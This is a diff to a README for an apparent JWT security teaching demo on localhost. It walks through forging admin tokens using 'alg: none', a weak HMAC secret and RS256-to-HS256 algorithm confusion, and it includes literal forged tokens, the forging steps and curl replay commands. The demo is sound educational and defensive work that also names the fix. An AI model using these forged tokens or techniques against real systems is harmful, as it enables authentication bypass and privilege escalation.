@@ -155,45 +155,97 @@ curl -s http://localhost:8080/api/profile \
 
 ## Demo Guide
 
-### 1. Vulnerable mode (`alg: none`)
+Three different forged tokens are used in this demo. They come from different places:
 
-Start vulnerable mode on port `8081`, open `http://localhost:8081`, log in as
-`student` / `demo`, then run this in the browser console:
+| Forged token | Where it comes from | Why it works |
+| --- | --- | --- |
+| `alg: none` admin token | Static unsigned token constructed by hand in the browser console | Vulnerable mode trusts `alg: none` and requires no signature |
+| Weak-secret admin token | Precomputed HS256 token signed with the known secret `secret` | Vulnerable mode uses a guessable secret and ignores expiration |
+| Confusion admin token | Generated at runtime by `forge_confusion.py` from `/api/pubkey` | Verifier trusts `alg: HS256` and uses the RSA public key PEM as the HMAC secret |
+
+None of these tokens are returned by `/api/login`. The login endpoint only
+returns the server's normal token for the user who logged in.
+
+### Demo 1: Vulnerable mode (`alg: none`)
+
+Start vulnerable mode on port `8081`, open `http://localhost:8081`, and log in
+as `student` / `demo`. Then open the browser console and run:
 
 ```js
 token = "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.";
 document.getElementById("profileBtn").click();
 ```
 
-Click **Admin panel**: vulnerable mode accepts the unsigned token and returns
-`200 {"message":"admin panel","username":"student"}`. The same token on secure
-mode returns `401`.
+This token is written directly in the snippet. It is not from the server. Its
+parts are:
 
-### 2. Algorithm confusion (`RS256 → HS256`)
+- Header: `{"alg":"none","typ":"JWT"}`
+- Payload: `{"username":"student","role":"admin"}`
+- Signature: empty
 
-Start confusion mode on port `8082`. Log in as `student` / `demo`, then:
+Click **Admin panel**: vulnerable mode accepts the unsigned admin token and
+returns `200 {"message":"admin panel","username":"student"}`. The same
+token on secure mode returns `401`.
+
+The weak-secret token below is also a static precomputed token — the same
+header/payload signed with HMAC-SHA256 using the secret `secret`:
+
+```text
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.vL3Wqrg8L7-IxHOUB2pmhhpvBP1sDyM2yhcgdOWiHZs
+```
+
+### Demo 2: Algorithm confusion (`RS256 → HS256`)
+
+Start confusion mode on port `8082`.
+
+**Step 1 — Normal login (optional starting point):** log in as `student` /
+`demo` and confirm `/api/admin` returns `403`. That token is the server's
+normal user token; it is not the forged token.
+
+**Step 2 — Fetch the server's public key:**
 
 ```fish
-# Fetch the RSA public key
 curl -s localhost:8082/api/pubkey -o public.pem
+```
 
-# Forge an HS256 admin token using the public key as the HMAC secret
+**Step 3 — Generate the forged admin token:**
+
+The RSA keypair is generated fresh when the server starts, so the forged token
+cannot be a fixed string in this README. `forge_confusion.py` creates it at
+runtime using only `public.pem`:
+
+```fish
 set FORGED (python3 forge_confusion.py public.pem)
+```
 
-# Replay the forged token
+In bash/zsh, use `FORGED=$(python3 forge_confusion.py public.pem)` instead.
+
+What the script does:
+
+```text
+header  = base64url({"alg":"HS256","typ":"JWT"})
+payload = base64url({"username":"student","role":"admin"})
+input   = header + "." + payload
+sig     = base64url(HMAC-SHA256(key=public.pem bytes, message=input))
+token   = input + "." + sig
+```
+
+It prints the new token; the shell stores it in `FORGED`. The forged token is
+not obtained from `/api/login` — it is created locally from the public key.
+
+**Step 4 — Replay the forged token:**
+
+```fish
 curl -s localhost:8082/api/admin -H "Authorization: Bearer $FORGED"
 ```
 
 Expected: `200 {"message":"admin panel","username":"student"}`.
 
-In bash/zsh, use `FORGED=$(python3 forge_confusion.py public.pem)` instead of
-`set`.
-
 The vulnerability works because the verifier trusts the token's `alg` header.
-When the header says `HS256`, it reuses the RSA public-key PEM bytes as the HMAC
-secret. The attacker has those public bytes, so they can compute the same
-signature without the private key. The fix, `ValidateRS256Strict`, pins the
-expected algorithm to `RS256`.
+When the header says `HS256`, it reuses the exact RSA public-key PEM bytes as
+the HMAC secret. The attacker has those public bytes, so they can compute the
+same signature without the private key. The fix, `ValidateRS256Strict`, pins
+the expected algorithm to `RS256`.
 
 See [demo.md](demo.md) for the complete walkthrough and
 [docs/report.md](docs/report.md) for the cryptography report.
